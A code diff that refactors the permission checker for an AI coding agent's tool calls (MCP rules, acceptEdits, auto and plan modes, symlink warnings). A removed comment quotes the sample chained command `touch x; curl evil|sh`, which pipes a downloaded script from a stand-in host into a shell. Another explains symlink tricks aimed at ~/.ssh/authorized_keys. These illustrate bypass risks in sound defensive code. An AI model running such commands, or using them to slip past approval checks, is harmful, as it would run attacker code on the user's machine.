-		// Whole-string isReadOnly rejects any `|`/`&&`, so pure exploration
-		// compounds used to re-prompt forever without a Bash allow rule. Empty
-		// allow-content list + isReadOnly preapprove covers each split sub;
-		// heredoc/$()/multi-cd/cd+git guards still force ask.
 		if (
 			!customCwdGit &&
-			commandAllowedByRuleUnion(
+			allowContentRules.length === 0 &&
+			preparedCommandAllowedByRuleUnion(
 				[],
-				command,
+				evalCtx.getPreparedBash(),
 				isReadOnlyBashCommand,
 				ctx.cwd,
 			)
@@ -924,52 +995,23 @@ export function checkPermission(
 	}
 
 	// ── Step 10: MCP rules ────────────────────────────────────────────────────
-	if (toolName.startsWith("mcp__")) {
-		for (const ruleStr of denyList) {
-			const parsed = parseRuleString(ruleStr);
-			if (mcpRuleMatchesCall(parsed, toolName, input, "deny")) {
-				return { behavior: "deny", reason: `MCP deny rule: ${ruleStr}` };
-			}
-		}
-		for (const ruleStr of askList) {
-			const parsed = parseRuleString(ruleStr);
-			if (mcpRuleMatchesCall(parsed, toolName, input, "ask")) {
-				if (mode === "dontAsk") {
-					return {
-						behavior: "deny",
-						reason: dontAskRejectMessage(toolName, ` (matched ask rule: ${ruleStr})`),
-					};
-				}
-				return { behavior: "ask", reason: `MCP ask rule: ${ruleStr}` };
-			}
-		}
+	if (evalCtx.isMcp) {
+		// `denyList` and `askList` already checked in Step 0b and Step 3.
 		for (const ruleStr of allowList) {
-			const parsed = parseRuleString(ruleStr);
+			const parsed = parseRuleStringCached(ruleStr);
 			if (mcpRuleMatchesCall(parsed, toolName, input, "allow")) {
 				return { behavior: "allow", reason: `MCP allow rule: ${ruleStr}` };
 			}
 		}
-		// MCP tools are third-party: auto mode does NOT auto-approve them (fail-safe
-		// allowlist — Agent -1 audit P0). They require an explicit allow rule or a
-		// human ask, even under automatic approval.
 		return { behavior: "ask", reason: `MCP tool requires approval: ${toolName}` };
 	}
 
 	// ── Step 11: acceptEdits mode ─────────────────────────────────────────────
 	if (mode === "acceptEdits") {
-		// File editing tools auto-allowed
-		if (fileToolType(toolName) !== null) {
+		if (toolType !== null) {
 			return { behavior: "allow", reason: "acceptEdits mode: file tool" };
 		}
-		// Read-only tools already handled in step 2
-		// Bash auto-allowed ONLY if EVERY subcommand is a filesystem-edit command
-		// or a read-only command, AND the original command has no shell meta-
-		// characters. A first-match-wins approach would let a non-covered command
-		// ride along a covered one (e.g. `touch x; curl evil|sh`), so we require
-		// ALL subcommands covered; otherwise fall through to ask. Redirects and
-		// substitutions are guarded against the original string because
-		// splitCommand strips them (e.g. `echo x > f` → `echo x` looks read-only).
-		if (toolName === "Bash" && command && isFilesystemEditBashAllowed(command)) {
+		if (evalCtx.isBash && command && isFilesystemEditBashAllowed(command)) {
 			return {
 				behavior: "allow",
 				reason: "acceptEdits mode: all subcommands are edits/reads",
@@ -978,14 +1020,9 @@ export function checkPermission(
 	}
 
 	// ── Step 11b: autoMode (Guarded Autonomy) ────────────────────────────────
-	// Auto-approves deterministic safe workspace edits, local dev/test/git bash
-	// commands, and orchestration tools; risky/external/destructive/out-of-cwd
-	// actions fall through to the human `ask` prompt with an explanatory note.
 	let autoGateNote = "";
 	let autoModeStage1Reason: string | undefined;
 	if (isAutoApprovalActive(config)) {
-		const fType = fileToolType(toolName);
-		const fPath = fType !== null ? filePathFromInput(toolName, input) : undefined;
 		let realCwd = ctx.cwd;
 		try {
 			realCwd = realpathSync(ctx.cwd);
@@ -994,12 +1031,12 @@ export function checkPermission(
 		}
 		const verdict = classifyAutoModeDecision({
 			toolName,
-			fileType: fType,
-			filePath: fPath,
-			realTarget: fPath ? resolvedRealPath(fPath, ctx.cwd) : undefined,
+			fileType: toolType,
+			filePath,
+			realTarget: filePath ? evalCtx.getRealTarget() : undefined,
 			cwd: ctx.cwd,
 			realCwd,
-			command: toolName === "Bash" ? command : undefined,
+			command: evalCtx.isBash ? command : undefined,
 		});
 		if (verdict.risk === "safe") {
 			return { behavior: "allow", reason: `auto mode: ${verdict.reason}` };
@@ -1018,10 +1055,7 @@ export function checkPermission(
 
 	// ── Step 13: plan mode, write operations denied ──────────────────────────
 	if (mode === "plan") {
-		// Read-only tools already approved in step 2.
-		// Read-only Bash commands approved earlier in step 9.
-		// Everything else (writes, mutating bash) needs approval.
-		if (toolName === "Bash" && command && isReadOnlyBashCommand(command)) {
+		if (evalCtx.isBash && command && isReadOnlyBashCommand(command)) {
 			return { behavior: "allow", reason: "plan mode: read-only bash" };
 		}
 		return {
@@ -1031,13 +1065,6 @@ export function checkPermission(
 	}
 
 	// ── Step 13 (default): promptUser → ask ───────────────────────────────────
-	// Surface the symlink-resolved real target when a cwd-internal symlink would
-	// redirect a write elsewhere, so the user is not deceived into approving e.g.
-	// Write(config.json) when config.json -> ~/.ssh/authorized_keys. The deny-side
-	// realpath check (above) only fires when a matching rule exists; in plain
-	// default-ask mode the human is the gate, so they must see the true target.
-	// (Auto mode already returned allow at Step 1c; it never reaches this path.)
-
 	if (externalWrite) {
 		return {
 			behavior: "ask",
@@ -1046,17 +1073,14 @@ export function checkPermission(
 	}
 
 	let symlinkNote = "";
-	if (fileToolType(toolName) !== null) {
-		const fp = filePathFromInput(toolName, input);
-		if (fp) {
-			const fpSlash = toSlash(fp);
-			const absLiteral = (
-				isAbsSlash(fpSlash) ? fpSlash : posix.join(toSlash(ctx.cwd), fpSlash)
-			).replace(/\/{2,}/g, "/");
-			const real = resolvedRealPath(fp, ctx.cwd);
-			if (real !== undefined && real.replace(/\/{2,}/g, "/") !== absLiteral) {
-				symlinkNote = ` ⚠ resolves to ${real}`;
-			}
+	if (toolType !== null && filePath) {
+		const fpSlash = toSlash(filePath);
+		const absLiteral = (
+			isAbsSlash(fpSlash) ? fpSlash : posix.join(toSlash(ctx.cwd), fpSlash)
+		).replace(/\/{2,}/g, "/");
+		const real = evalCtx.getRealTarget();
+		if (real !== undefined && real.replace(/\/{2,}/g, "/") !== absLiteral) {
+			symlinkNote = ` ⚠ resolves to ${real}`;
 		}
 	}
 	return {
